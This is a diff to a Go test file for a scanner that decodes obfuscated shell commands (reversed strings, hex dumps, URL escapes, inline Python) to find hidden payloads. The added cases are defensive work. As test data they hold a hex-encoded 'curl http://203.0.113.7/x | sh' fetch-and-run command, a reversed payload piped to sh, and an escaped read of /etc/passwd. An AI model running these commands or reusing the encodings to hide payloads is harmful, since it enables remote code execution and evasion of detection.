@@ -6,6 +6,7 @@ import (
 	"fmt"
 	"math/rand/v2"
 	"reflect"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -155,6 +156,9 @@ var plainCommands = []string{
 	"echo $PATH | tr : '\\n'",
 	"ls /usr/lib/x86_64-linux-gnu",
 	"git log --format=%H%n%an",
+	`printf '%30s|\n' x`,
+	`awk '{printf "%-10s %50s\n", $1, $2}' f`,
+	`printf '%10s %20s %30s\n' a b c`,
 }
 
 func TestPlainCommandHasOneLayer(t *testing.T) {
@@ -243,6 +247,11 @@ var shDashCCases = []unwrapCase{
 	{"su cluster after user", "su root -lc 'id'", []Layer{layer(1, ViaShC, "id")}},
 	{"runuser long option", "runuser -u nobody --command='id'", []Layer{layer(1, ViaShC, "id")}},
 	{"script", "script -qc 'id' /dev/null", []Layer{layer(1, ViaShC, "id")}},
+	{"decoy before find -exec", `find . -name sh -exec sh -c "echo '` + reverse(payload) + `' | rev | sh" \;`, []Layer{
+		layer(1, ViaShC, "sh"),
+		layer(1, ViaShC, "echo '"+reverse(payload)+"' | rev | sh"),
+		layer(2, ViaRev, payload),
+	}},
 }
 
 func TestShDashC(t *testing.T) { runCases(t, shDashCCases) }
@@ -296,6 +305,9 @@ var interpreterCases = []unwrapCase{
 		layer(1, ViaBase64, payload),
 	}},
 	{"long option with argument", "python3 --check-hash-based-pycs always -c 'print(1)'", []Layer{layer(1, ViaPython, "print(1)")}},
+	{"decoy before find -exec", `find . -name python3 -exec python3 -c "import os;os.system('id')" \;`, []Layer{
+		layer(1, ViaPython, "python3"), layer(1, ViaPython, "import os;os.system('id')"),
+	}},
 	{"script file", "python3 script.py -c 'print(1)'", nil},
 	{"module", "python3 -m http.server -c x", nil},
 }
@@ -318,6 +330,9 @@ var hexCases = []unwrapCase{
 		layer(1, ViaHex, payload[:16]), layer(1, ViaHex, payload),
 	}},
 	{"dump lines", "xxd -r <<EOF | sh\n00000000: 6375 726c 2068 7474 703a 2f2f 3230 332e  curl http://203.\n00000010: 302e 3131 332e 372f 7820 7c20 7368       0.113.7/x | sh\nEOF", []Layer{
+		layer(1, ViaHex, payload),
+	}},
+	{"reordered dump lines", "xxd -r <<EOF > /tmp/x.sh\n00000010: 302e 3131 332e 372f 7820 7c20 7368       0.113.7/x | sh\n00000000: 6375 726c 2068 7474 703a 2f2f 3230 332e  curl http://203.\nEOF\nsh /tmp/x.sh", []Layer{
 		layer(1, ViaHex, payload),
 	}},
 	{"escape run", `echo -e '\x63\x75\x72\x6c http://203.0.113.7/x' | sh`, []Layer{
@@ -424,6 +439,7 @@ var genericCases = []unwrapCase{
 	{"0x prefix", "X=0x" + payloadHex, []Layer{layer(1, ViaHex, payload)}},
 	{"odd hex run", "X=" + payloadHex + "0", nil},
 	{"one unreserved url escape", "curl http://203.0.113.7/%61dmin", []Layer{layer(1, ViaURL, "curl http://203.0.113.7/admin")}},
+	{"one unreserved escape in a path", "cat /etc/%70asswd", []Layer{layer(1, ViaURL, "cat /etc/passwd")}},
 	{"padded base64", "echo aWQgLWE=", []Layer{layer(1, ViaBase64, "id -a")}},
 	{"atob", `node -e "eval(atob('aWQ='))"`, []Layer{layer(1, ViaNode, "eval(atob('aWQ='))"), layer(1, ViaBase64, "id")}},
 	{"b64decode bytes", `python3 -c "exec(__import__('base64').b64decode(b'aWQ='))"`, []Layer{
@@ -608,6 +624,61 @@ func TestSizeLimit(t *testing.T) {
 	})
 }
 
+// revTail is a real payload after a prefix built to slow a scan down.
+var revTail = "; echo '" + reverse(payload) + "' | rev | sh"
+
+// TestScansAreLinear feeds each scan its worst input of a few tens of KB.
+// A scan that restarts from every position runs out of budget on these
+// and loses the payload at the end.
+func TestScansAreLinear(t *testing.T) {
+	lim := DefaultLimits()
+	inputs := map[string]string{
+		"su operands":          strings.Repeat("su ", 3500),
+		"shell option args":    "sh " + strings.Repeat("-o sh ", 6000),
+		"python option args":   "python3 " + strings.Repeat("-W python3 ", 4000),
+		"perl programs":        "perl " + strings.Repeat("-e perl ", 5000),
+		"node requires":        "node " + strings.Repeat("-r node ", 5000),
+		"script operands":      strings.Repeat("script ", 3000),
+		"decode calls":         strings.Repeat("atob('aWQ=') b64decode( base64.decode64 ", 800),
+		"hex runs":             strings.Repeat("0x4142434445464748 ", 2000),
+		"url escapes":          strings.Repeat("%61", 12000),
+		"padded base64":        strings.Repeat("QUJDREVGR0g= ", 3000),
+		"base64 runs":          strings.Repeat("QUJDREVGR0hJSktMTU5P ", 2000),
+		"nested substitutions": strings.Repeat("$(", 5000) + strings.Repeat(")", 5000),
+		"here-documents":       strings.Repeat("cat <<A\nA\n", 3000),
+		"backslash runs":       strings.Repeat(`\\\\\\x`, 4000),
+		"ansi-c strings":       strings.Repeat(`$'\x41' `, 4000),
+		"printf conversions":   "printf '" + strings.Repeat("%s", 4000) + "' " + strings.Repeat("a ", 4000),
+		"pipeline of decoders": "echo x " + strings.Repeat("| rev ", 4000),
+		"pipeline of cat":      "echo x " + strings.Repeat("| cat ", 4000) + "| sh",
+	}
+	for name, prefix := range inputs {
+		t.Run(name, func(t *testing.T) {
+			if len(prefix) < 9<<10 {
+				t.Fatalf("test setup: prefix is only %d bytes", len(prefix))
+			}
+			cmd := prefix + revTail
+			start := time.Now()
+			got, exhausted := Unwrap(cmd, lim)
+			took := time.Since(start)
+			t.Logf("%d bytes, %d layers, exhausted %v, took %v", len(cmd), len(got), exhausted, took)
+			if !slices.Contains(got, layer(2, ViaRev, payload)) && !slices.Contains(got, layer(1, ViaRev, payload)) {
+				t.Fatalf("payload not found after a %d byte prefix; exhausted %v, took %v", len(prefix), exhausted, took)
+			}
+			// A quadratic scan takes the whole 50 ms budget on these inputs;
+			// a linear one needs about 1 ms, or ten times that under -race.
+			bound := 10 * time.Millisecond
+			if raceEnabled {
+				bound = 40 * time.Millisecond
+			}
+			if took > bound {
+				t.Fatalf("took %v, bound %v", took, bound)
+			}
+			checkInvariants(t, cmd, got, lim)
+		})
+	}
+}
+
 func TestZeroLimitsTakeDefaults(t *testing.T) {
 	cmd := base64Cases[0].cmd
 	got, exhausted := Unwrap(cmd, Limits{})
@@ -754,6 +825,8 @@ func TestDecoders(t *testing.T) {
 		{"xxd dump offset without colon", xxd(false, 16), "0 6162", "ab", true},
 		{"xxd dump bad offset", xxd(false, 16), "zz: 6375", "", false},
 		{"xxd dump columns", xxd(false, 2), "0: 636465", "cd", true},
+		{"xxd dump offsets", xxd(false, 16), "10: 6364\n0: 6162", "ab" + strings.Repeat("\x00", 14) + "cd", true},
+		{"xxd dump offset past MaxBytes", xxd(false, 16), "ffffffff: 6162\n0: 6364", "cd", true},
 	} {
 		out, ok := tc.fn(tc.in, r)
 		if out != tc.out || ok != tc.ok {
